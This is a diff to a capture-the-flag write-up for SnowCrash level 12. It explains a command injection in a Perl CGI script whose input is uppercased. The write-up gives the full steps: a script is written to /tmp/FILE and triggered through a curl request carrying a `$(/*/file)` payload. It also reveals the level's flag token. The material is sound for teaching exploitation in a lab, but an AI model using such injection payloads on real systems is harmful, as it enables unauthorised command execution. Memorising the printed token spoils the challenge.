@@ -1,10 +1,10 @@
 # Abstract
 
 ```shell
-level12@SnowCrash:~$ echo "getflag > /tmp/file" > /tmp/SCRIPT.SH
-level12@SnowCrash:~$ chmod 777 /tmp/SCRIPT.SH
-level12@SnowCrash:~$ curl 'http://localhost:4646/level12.pl?x=$(/*/SCRIPT.SH)'
-level12@SnowCrash:~$ cat /tmp/file
+level12@SnowCrash:~$ echo "getflag > /tmp/flag" > /tmp/FILE
+level12@SnowCrash:~$ chmod 777 /tmp/FILE
+level12@SnowCrash:~$ curl 'http://localhost:4646/level12.pl?x=$(/*/file)'
+level12@SnowCrash:~$ cat /tmp/flag
 Check flag.Here is your token : g1qKMiRpXf53AWhDaU7FEkczr
 ```
 
@@ -92,6 +92,57 @@ Let us now analyze if and how the parameter are used in the script. `n(t(param("
 
 With that the subroutine `t` is called whose return is the argument for subroutine `n`. [[xxx]](https://perldoc.perl.org/perlsub), [[ccc]](https://perldoc.perl.org/functions/sub)
 
-The return values of the subroutines are not relevant for us. The injection of a command can take place at the following line containing the following script part `egrep "^$xx" /tmp/xd 2>&1`.
+The return values of the subroutines are not relevant for us. The injection of a command can take place at the following line containing the following script part `egrep "^$xx" /tmp/xd 2>&1`, to be more specific `$xx`.
+A simple file with the content `getflag > /tmp/file` should be sufficient. 
 
-The only thing we now have to do, is to reverse the transformation of `$xx` to where we pass it as the first parameter `x`.
+But how to name the file and the respective variable input `x`, so that the injected command will be executed?
+
+We have to reverse the transformation of `$xx` to where we pass it as the first parameter `x`.
+
+Here we have a substitution regex `s/PATTERN/SUBSTITUTE`, that searches for `PATTERN` and replaces it with `SUBSTITUTE`. As `SUBSTITUTE` is empty, this line is not affecting us. [[ccc]](https://perldoc.perl.org/perlrequick)
+
+```shell
+  $xx =~ s/\s.*//;
+```
+
+The following line transforms (`tr`) all lower letters (`a-z`) of the given string variable into upper ones (`A-Z`). [[vvv]](https://www.geeksforgeeks.org/perl-tr-operator/)
+
+`=~` is the operator testing a regular expression in perl. [[hhh]](https://stackoverflow.com/questions/10019049/what-does-do-in-perl)
+
+```shell
+  $xx =~ tr/a-z/A-Z/;
+```
+
+So whatever `x` we enter, it will be transformed to upper case. Our filename therefore needs to uppercase too.
+
+## Command injection
+
+Putting it all together, we need a file for the command injection that doesn't contain lower case characters in its name (`FILE`). The output of the command injection should be stored in a dedicated file (`flag`).
+
+```shell
+level12@SnowCrash:~$ echo "getflag > /tmp/flag" > /tmp/FILE
+level12@SnowCrash:~$ chmod 777 /tmp/FILE
+```
+
+Then we just pass the file name as argument in a `curl` command call or a browser call and the injected command `getflag` should be executed.
+
+```shell
+level12@SnowCrash:~$ curl 'http://localhost:4646/level12.pl?x=$(/*/file)'
+```
+
+Now we just need to print the content:
+```shell
+level12@SnowCrash:~$ cat /tmp/flag
+Check flag.Here is your token : g1qKMiRpXf53AWhDaU7FEkczr
+```
+
+
+***
+
+# Sources
+
+***
+
+# Appendix
+
+https://tldp.org/LDP/abs/html/x17129.html#CARETREF
